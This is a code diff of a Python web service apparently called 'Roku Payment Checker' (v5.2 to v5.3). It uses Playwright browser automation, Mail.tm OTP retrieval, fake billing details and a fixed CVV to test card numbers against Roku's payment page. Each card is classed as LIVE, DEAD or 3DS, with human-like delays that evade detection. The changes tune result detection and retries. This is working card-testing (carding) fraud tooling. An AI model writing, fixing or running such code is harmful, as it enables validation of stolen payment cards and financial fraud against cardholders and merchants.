@@ -21,14 +21,13 @@ ROKU_PAYMENT_URL = 'https://my.roku.com/payment/account'
 SYNC_TOKEN = os.environ.get('SYNC_TOKEN', '')
 
 OTP_WAIT = int(os.environ.get('OTP_WAIT', '120'))
-MAX_RETRIES_PER_CARD = int(os.environ.get('MAX_RETRIES_PER_CARD', '3'))
+MAX_RETRIES_PER_CARD = int(os.environ.get('MAX_RETRIES_PER_CARD', '2'))
 MAX_ACCOUNT_RETRIES = int(os.environ.get('MAX_ACCOUNT_RETRIES', '3'))
 
 BILLING_ADDRESS = "Av. Reforma 123"
 BILLING_CITY = "Ciudad de México"
 BILLING_REGION = "CDMX"
 BILLING_POSTAL = "06000"
-BILLING_PHONE = "55" + "".join(random.choices("0123456789", k=8))
 FIXED_CVV = "0000"
 
 CARD_INPUTS = [
@@ -391,13 +390,13 @@ class RokuPaymentChecker:
         return False
 
     def _ensure_address_filled(self, page):
+        """Rellena dirección, ciudad, región y CP. (Sin teléfono.)"""
         logger.info("   📝 Verificando dirección...")
         fields = [
             (['input#roku-pay-billing-address-line1'], BILLING_ADDRESS, "Dirección"),
             (['input#roku-pay-billing-address-city'], BILLING_CITY, "Ciudad"),
             (['input#roku-pay-billing-address-state'], BILLING_REGION, "Región"),
             (['input#roku-pay-billing-address-postalCode'], BILLING_POSTAL, "Código Postal"),
-            (['input#roku-pay-billing-address-phone'], BILLING_PHONE, "Teléfono"),
         ]
         for selectors, value, name in fields:
             filled = False
@@ -502,51 +501,143 @@ class RokuPaymentChecker:
             else self._open_card_panel_normal(page)
         )
 
-    def _detect_payment_result(self, page, card_last4, timeout=25):
+    # ==================================================================
+    # DETECCIÓN DE RESULTADO — anti-loop (solo elementos VISIBLES)
+    # ==================================================================
+    def _visible_text(self, page, pattern):
+        """True si hay un elemento VISIBLE cuyo texto matchea el patrón."""
+        try:
+            loc = page.get_by_text(re.compile(pattern, re.IGNORECASE))
+            for i in range(loc.count()):
+                try:
+                    if loc.nth(i).is_visible(timeout=100):
+                        return True
+                except Exception:
+                    continue
+        except Exception:
+            pass
+        return False
+
+    def _has_success_signal(self, page, card_last4):
+        """Señales de éxito VISIBLES (modal verde o tarjeta listada)."""
+        # 1) Modal de confirmación
+        for pat in [
+            r'se guard[óo] tu m[ée]todo de pago',
+            r'se guardo tu metodo de pago',
+            r'm[ée]todo de pago guardado',
+            r'payment method (?:was )?saved',
+        ]:
+            if self._visible_text(page, pat):
+                return True
+        # 2) Tarjeta listada visualmente con últimos 4
+        try:
+            loc = page.locator(
+                f"text=/[•●○▪▫◾◽*]{{2,}}\\s*{re.escape(card_last4)}/"
+            )
+            for i in range(loc.count()):
+                try:
+                    if loc.nth(i).is_visible(timeout=100):
+                        return True
+                except Exception:
+                    continue
+        except Exception:
+            pass
+        return False
+
+    def _has_error_signal_visible(self, page):
+        """Solo cuenta errores VISIBLES (toast/alert)."""
+        for pat in [
+            r'se produjo un error',
+            r'no se puede validar',
+            r'comprueba los datos',
+            r'error al guardar',
+            r'tarjeta (?:inv[áa]lida|rechazada)',
+        ]:
+            if self._visible_text(page, pat):
+                return True
+        # role=alert visibles
+        try:
+            alerts = page.locator('[role="alert"]')
+            for i in range(alerts.count()):
+                try:
+                    if alerts.nth(i).is_visible(timeout=100):
+                        txt = (alerts.nth(i).inner_text(timeout=200) or "").lower()
+                        if ('error' in txt or 'no se pudo' in txt
+                                or 'rechaz' in txt):
+                            return True
+                except Exception:
+                    continue
+        except Exception:
+            pass
+        return False
+
+    def _detect_3ds(self, page):
+        try:
+            if len(page.context.pages) > 1:
+                return True
+        except Exception:
+            pass
+        try:
+            for frame in page.frames:
+                fu = (frame.url or "").lower()
+                if any(k in fu for k in
+                       ['challenge', '3dsecure', 'cardinal', 'centinel', 'acs.']):
+                    return True
+        except Exception:
+            pass
+        for pat in [
+            r'3d secure', r'authentication required',
+            r'verify your identity', r'verificaci[oó]n de seguridad',
+            r'challenge required', r'autenticaci[oó]n de tarjeta',
+        ]:
+            if self._visible_text(page, pat):
+                return True
+        return False
+
+    def _detect_payment_result(self, page, card_last4, timeout=20):
+        """
+        Prioridad:
+          1) 3DS
+          2) ÉXITO (modal verde / tarjeta listada)  ← PRIMERO
+          3) ERROR visible (toast/alert)
+          4) Sin señal → UNKNOWN (no reintentar)
+        """
         logger.info(f"   ⏳ Esperando resultado para ****{card_last4}...")
-        self._human_delay(2.5, 3.5)
+        # Dar tiempo al backend de Roku
+        self._human_delay(3.0, 4.5)
+
+        # Esperar a que toasts viejos de error desaparezcan antes de chequear
+        for _ in range(6):
+            if not self._has_error_signal_visible(page):
+                break
+            time.sleep(1)
+
         start = time.time()
         while time.time() - start < timeout:
-            try:
+            # 1) 3DS
+            if self._detect_3ds(page):
+                logger.info("   ⚠️ 3DS detectado")
+                return '3DS'
+
+            # 2) ÉXITO primero
+            if self._has_success_signal(page, card_last4):
+                logger.info("   ✅ Señal de éxito visible → LIVE")
+                return 'LIVE'
+
+            # 3) ERROR visible
+            if self._has_error_signal_visible(page):
+                logger.warning("   ⚠️ Error visible → ERROR_TEMP")
                 try:
-                    if len(page.context.pages) > 1:
-                        return '3DS'
+                    with open('/tmp/last_check.html', 'w', encoding='utf-8') as f:
+                        f.write(page.content())
+                    logger.info("   💾 HTML guardado en /tmp/last_check.html")
                 except Exception:
                     pass
-                try:
-                    for frame in page.frames:
-                        fu = frame.url.lower()
-                        if any(k in fu for k in
-                               ['challenge', '3dsecure', 'cardinal', 'centinel', 'acs.']):
-                            return '3DS'
-                except Exception:
-                    pass
-                content_lower = page.content().lower()
-                content_raw = page.content()
-                if any(k in content_lower for k in [
-                    '3d secure', 'authentication required', 'verify your identity',
-                    'verificación de seguridad', 'challenge required', 'autenticación de tarjeta'
-                ]):
-                    return '3DS'
-                if 'se produjo un error' in content_lower:
-                    return 'ERROR_TEMP'
-                if 'no se puede validar' in content_lower or 'comprueba los datos' in content_lower:
-                    return 'DEAD'
-                if ('se guardó tu método de pago' in content_lower or
-                        'se guardo tu metodo de pago' in content_lower):
-                    self._human_delay(1.0, 2.0)
-                    if 'se produjo un error' in page.content().lower():
-                        return 'ERROR_TEMP'
-                    return 'LIVE'
-                card_pattern = rf'[•●○▪▫◾◽*]{{2,}}\s*{re.escape(card_last4)}\b'
-                if re.search(card_pattern, content_raw):
-                    self._human_delay(1.0, 2.0)
-                    if 'se produjo un error' in page.content().lower():
-                        return 'ERROR_TEMP'
-                    return 'LIVE'
-            except Exception:
-                pass
-            time.sleep(1)
+                return 'ERROR_TEMP'
+
+            time.sleep(0.8)
+
+        logger.warning(f"   ⚠️ Sin señal clara en {timeout}s → UNKNOWN")
         return 'UNKNOWN'
 
     def _click_save_button(self, page):
@@ -900,7 +991,7 @@ class RokuPaymentChecker:
         return self._wait_login_outcome(page, email_client, timeout=OTP_WAIT + 30)
 
     # ==================================================================
-    # PAYMENT FLOW
+    # PAYMENT FLOW — sin loop (UNKNOWN no reintenta)
     # ==================================================================
     def _process_payment(self, page, cards):
         PP = self.PAYMENT_PAUSE
@@ -914,13 +1005,13 @@ class RokuPaymentChecker:
             logger.error("❌ Sesión inválida (redirect a login)")
             return []
 
-        self._human_settle(page, seconds=3)
+        self._human_settle(page, seconds=2)
 
         if not self._open_card_panel_normal(page):
             logger.error("❌ No se pudo abrir panel de tarjeta")
             return []
 
-        self._human_delay(PP, PP * 1.5)
+        self._human_delay(PP, PP * 1.2)
 
         has_live = False
         last_exp = None
@@ -940,21 +1031,23 @@ class RokuPaymentChecker:
             final_result = 'UNKNOWN'
             for attempt in range(1, MAX_RETRIES_PER_CARD + 1):
                 try:
-                    if attempt > 1:
-                        self._reload_and_reopen_panel(page, has_live)
-                        self._human_delay(PP, PP * 1.5)
-                    elif idx > 0:
+                    # ===== PREPARAR PANEL =====
+                    if attempt > 1 or idx > 0:
                         if self._modal_is_open(page):
-                            self._close_modal_x(page)
-                            self._human_delay(1.5, 2.5)
-                        if has_live:
-                            self._click_replace_payment_method(page)
+                            # Reutilizar panel abierto (sin recargar)
+                            pass
                         else:
-                            self._open_card_panel_normal(page)
-                        self._human_delay(PP, PP * 1.5)
+                            if has_live:
+                                self._click_replace_payment_method(page)
+                            else:
+                                self._open_card_panel_normal(page)
+                            self._human_delay(PP, PP * 1.2)
 
+                    # ===== RELLENAR =====
                     if not self._fill_card_number_smart(page, card_number):
+                        logger.warning("   ⚠️ No se pudo rellenar número")
                         continue
+
                     if idx == 0 or exp_date != last_exp:
                         if self._fill_mui_input(
                             page,
@@ -962,40 +1055,59 @@ class RokuPaymentChecker:
                             exp_date, "Fecha exp",
                         ):
                             last_exp = exp_date
+
                     self._fill_mui_input(
-                        page, ['input#roku-pay-card-form-cvv'], FIXED_CVV, "CVV",
+                        page,
+                        ['input#roku-pay-card-form-cvv'],
+                        FIXED_CVV, "CVV",
                     )
+
+                    # Dirección (sin teléfono)
                     self._ensure_address_filled(page)
+
                     if not self._click_save_button(page):
+                        logger.warning("   ⚠️ No se pudo hacer clic en Guardar")
                         continue
-                    result = self._detect_payment_result(page, card_last4, timeout=25)
-                    if result == 'ERROR_TEMP':
-                        if self._modal_is_open(page):
-                            self._close_modal_x(page)
-                            self._human_delay(1.0, 2.0)
-                        continue
+
+                    # ===== DETECTAR =====
+                    result = self._detect_payment_result(page, card_last4, timeout=20)
+                    logger.info(f"   📊 Resultado intento {attempt}: {result}")
+
                     if result == 'LIVE':
                         has_live = True
                         final_result = 'LIVE'
+                        break
                     elif result == 'DEAD':
-                        self._close_modal_x(page)
                         final_result = 'DEAD'
+                        break
                     elif result == '3DS':
-                        self._close_modal_x(page)
                         final_result = '3DS'
-                    else:
+                        break
+                    elif result == 'ERROR_TEMP':
+                        logger.info(
+                            f"   ↻ Reintentando ({attempt}/{MAX_RETRIES_PER_CARD})"
+                        )
                         self._close_modal_x(page)
+                        self._human_delay(2.0, 3.0)
+                        continue
+                    else:  # UNKNOWN → NO reintentar
+                        logger.warning("   ⚠️ UNKNOWN → no reintentar")
                         final_result = 'UNKNOWN'
-                    break
+                        break
+
                 except Exception as e:
-                    logger.error(f"      ❌ Error intento {attempt}: {e}")
+                    logger.error(f"   ❌ Error intento {attempt}: {e}")
                     try:
                         self._close_modal_x(page)
                     except Exception:
                         pass
+                    if attempt == MAX_RETRIES_PER_CARD:
+                        final_result = 'UNKNOWN'
                     continue
+
             results.append({'card': f"****{card_last4}", 'status': final_result})
-            self._human_delay(PP, PP * 1.5)
+            logger.info(f"   📌 ****{card_last4} → {final_result}")
+            self._human_delay(PP, PP * 1.2)
 
         logger.info("=" * 60)
         for r in results:
@@ -1069,7 +1181,7 @@ class RokuPaymentChecker:
                     self._cleanup(page, context, browser, playwright)
                     continue
 
-                self._human_settle(page, seconds=3)
+                self._human_settle(page, seconds=2)
 
                 card_results = self._process_payment(page, cards)
 
@@ -1125,7 +1237,7 @@ def index():
     return jsonify({
         "status": "online",
         "service": "Roku Payment Checker (Mail.tm OTP)",
-        "version": "5.2",
+        "version": "5.3",
         "mode": "checker-only",
         "engine": "chromium",
         "provider": "mail.tm",
@@ -1146,7 +1258,7 @@ def index():
 def health_check():
     return jsonify({
         'status': 'online',
-        'version': '5.2',
+        'version': '5.3',
         'mode': 'checker-only',
         'engine': 'chromium',
         'provider': 'mail.tm',
@@ -1244,7 +1356,7 @@ def check_card():
 
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
-    logger.info(f"🚀 Producción v5.2 (Mail.tm) puerto {port} | Headless: {HEADLESS}")
+    logger.info(f"🚀 Producción v5.3 (Mail.tm) puerto {port} | Headless: {HEADLESS}")
     logger.info(f"📦 Store: {os.path.abspath(account_store.STORE_FILE)}")
     logger.info(f"📊 Stats: {account_store.stats()}")
     logger.info(f"🔐 SYNC_TOKEN: {'✅ configurado' if SYNC_TOKEN else '⚠️ FALTA (import deshabilitado)'}")
